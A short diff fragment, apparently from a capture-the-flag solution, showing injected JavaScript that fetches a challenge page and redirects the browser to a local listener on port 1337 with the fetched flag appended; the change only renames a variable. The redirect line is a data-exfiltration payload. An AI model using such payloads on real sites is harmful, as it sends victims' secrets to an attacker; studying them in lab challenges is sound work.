@@ -693,8 +693,8 @@ fetch("http://challenge.localhost/entry", {
   })
 })
   .then(response => response.text())
-  .then(realFlag => {
-    window.location = "http://localhost:1337/?flag=" + realFlag;
+  .then(flag => {
+    window.location = "http://localhost:1337/?flag=" + flag;
   });
 </script>
 
